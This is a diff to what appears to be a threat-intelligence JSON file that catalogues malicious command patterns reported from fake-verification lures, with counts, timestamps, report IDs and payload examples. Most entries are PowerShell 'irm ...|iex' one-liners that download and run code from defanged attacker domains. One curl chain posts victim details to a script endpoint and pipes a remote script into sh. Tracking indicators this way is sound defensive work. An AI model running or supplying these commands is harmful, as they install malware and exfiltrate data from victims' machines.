@@ -1,12 +1,11 @@
 [
   {
     "Pattern": "irm '<URL>'|iex;",
-    "DistinctPayloadCount": 53,
-    "ReportCount": 53,
-    "FirstSeen": "2026-12-10T19:21:14.589000+00:00",
+    "DistinctPayloadCount": 52,
+    "ReportCount": 52,
+    "FirstSeen": "2026-12-10T21:32:35.647000+00:00",
     "LastSeen": "2026-12-17T09:52:24.609000+00:00",
     "ReportIds": [
-      "cmxhy0c4302060omlqm7mtf7v",
       "cmxi2p95803070omlj621r68l",
       "cmxiaxhkq03h90omllj4bthff",
       "cmxj0s72n05pz0omlynjam8gy",
@@ -109,7 +108,6 @@
       "irm 'browser.older-codes.beer/ff806684d68193bf'|iex;",
       "irm 'cloflare-codes.beer/46ec41911a16200f'|iex;",
       "irm 'cloflare-codes.beer/86f67f4476559a26'|iex;",
-      "irm 'cloflare-codes.beer/c3e590a23e13fac9'|iex;",
       "irm 'cloflare-codes.beer/c4ae5e32790eac6a'|iex;",
       "irm 'cloflare-codes.beer/ca3753ea7dd05787'|iex;",
       "irm 'cloflare-codes.beer/eab7e6ee690ac634'|iex;",
@@ -231,29 +229,6 @@
     ]
   },
   {
-    "Pattern": "irm <URL>|iex",
-    "DistinctPayloadCount": 6,
-    "ReportCount": 6,
-    "FirstSeen": "2026-12-10T19:19:56.737000+00:00",
-    "LastSeen": "2026-12-14T17:42:12.562000+00:00",
-    "ReportIds": [
-      "cmxhxynzs01z60omlf13l7ghk",
-      "cmxhy0s5s021f0oml3vdbe0yr",
-      "cmxiay07c03ic0omlfv3mbl2i",
-      "cmximo5cb050b0oml6cj0dkv8",
-      "cmxinnika05cs0omlit482glc",
-      "cmxnk8duc12340omlq9gvxtw7"
-    ],
-    "PayloadExamples": [
-      "irm https://reptllsch01[.]cc/cdn/sync/traffic?r=3722|iex",
-      "irm https://reptllsch01[.]cc/cdn/sync/traffic?r=7e85|iex",
-      "irm https://reptllsch01[.]cc/cdn/sync/traffic?r=a2f3|iex",
-      "irm https://reptllsch01[.]cc/cdn/sync/traffic?r=d121|iex",
-      "irm https://sslyytocx22[.]cc/cdn/sync/traffic?r=6406|iex",
-      "irm https://umttlsche01[.]cc/cdn/sync/traffic?r=76a5|iex"
-    ]
-  },
-  {
     "Pattern": "curl -sL -d \"id=<UUID>&location=Europe%2FAmsterdam%20%7C%20en-US&siteUrl=<ENCODED_URL>&os=Linux%20x86_64&lastVisitAt=<TIMESTAMP>&lastShellAt=<TIMESTAMP>\" \"<URL>\" && curl -fsSL \"<URL>\" | sh",
     "DistinctPayloadCount": 5,
     "ReportCount": 5,
@@ -272,6 +247,25 @@
       "curl -sL -d \"id=7d287e58-ee06-46f2-8782-d7af9a575b6b&location=Europe%2FAmsterdam%20%7C%20en-US&siteUrl=https%3A%2F%2Fmidfloridapetroleum[.]com%2F&os=Linux%20x86_64&lastVisitAt=2026-12-15T00%3A42%3A37.049Z&lastShellAt=2026-12-15T00%3A42%3A37.049Z\" \"https://script[.]google[.]com/macros/s/AKfycbwR4W_Fm4dL82LZC49P_G58-W06_Z_TMez_MEHLaklDe_nTe5wlqlWBsD02XGR-KYIX3A/exec\" && curl -fsSL \"https://softify[.]lat/u/8ecec3ba\" | sh",
       "curl -sL -d \"id=823e49b5-8fcb-445b-911d-180710084c1b&location=Europe%2FAmsterdam%20%7C%20en-US&siteUrl=https%3A%2F%2Fprothomjanata[.]com%2F&os=Linux%20x86_64&lastVisitAt=2026-12-11T06%3A44%3A08.425Z&lastShellAt=2026-12-11T06%3A44%3A08.425Z\" \"https://script[.]google[.]com/macros/s/AKfycbwR4W_Fm4dL82LZC49P_G58-W06_Z_TMez_MEHLaklDe_nTe5wlqlWBsD02XGR-KYIX3A/exec\" && curl -fsSL \"https://softify[.]lat/u/8ecec3ba\" | sh",
       "curl -sL -d \"id=87ad8a8b-73db-40b2-8d8c-44cd097b5d10&location=Europe%2FAmsterdam%20%7C%20en-US&siteUrl=https%3A%2F%2Fmkrconsultant[.]com%2F&os=Linux%20x86_64&lastVisitAt=2026-12-11T06%3A46%3A01.815Z&lastShellAt=2026-12-11T06%3A46%3A01.815Z\" \"https://script[.]google[.]com/macros/s/AKfycbwR4W_Fm4dL82LZC49P_G58-W06_Z_TMez_MEHLaklDe_nTe5wlqlWBsD02XGR-KYIX3A/exec\" && curl -fsSL \"https://softify[.]lat/u/8ecec3ba\" | sh"
+    ]
+  },
+  {
+    "Pattern": "irm <URL>|iex",
+    "DistinctPayloadCount": 4,
+    "ReportCount": 4,
+    "FirstSeen": "2026-12-11T01:23:20.917000+00:00",
+    "LastSeen": "2026-12-14T17:42:12.562000+00:00",
+    "ReportIds": [
+      "cmxiay07c03ic0omlfv3mbl2i",
+      "cmximo5cb050b0oml6cj0dkv8",
+      "cmxinnika05cs0omlit482glc",
+      "cmxnk8duc12340omlq9gvxtw7"
+    ],
+    "PayloadExamples": [
+      "irm https://reptllsch01[.]cc/cdn/sync/traffic?r=7e85|iex",
+      "irm https://reptllsch01[.]cc/cdn/sync/traffic?r=a2f3|iex",
+      "irm https://reptllsch01[.]cc/cdn/sync/traffic?r=d121|iex",
+      "irm https://sslyytocx22[.]cc/cdn/sync/traffic?r=6406|iex"
     ]
   },
   {
@@ -556,11 +550,10 @@
   {
     "Pattern": "IRM <URL>\"h\"/wiktor1992kl/sds37465-df459-kcne8xhf-ajdf55/ea25409061fa | IEX",
     "DistinctPayloadCount": 1,
-    "ReportCount": 6,
-    "FirstSeen": "2026-12-10T19:21:46.565000+00:00",
+    "ReportCount": 5,
+    "FirstSeen": "2026-12-12T01:36:49.036000+00:00",
     "LastSeen": "2026-12-17T09:42:00.151000+00:00",
     "ReportIds": [
-      "cmxhy10rs021w0omlcwy96c55",
       "cmxjqv6fh071i0omlfofgr2fp",
       "cmxjqvcx7072d0omlzor54wlc",
       "cmxrdcvdg03qj0omlsu3uf3xd",
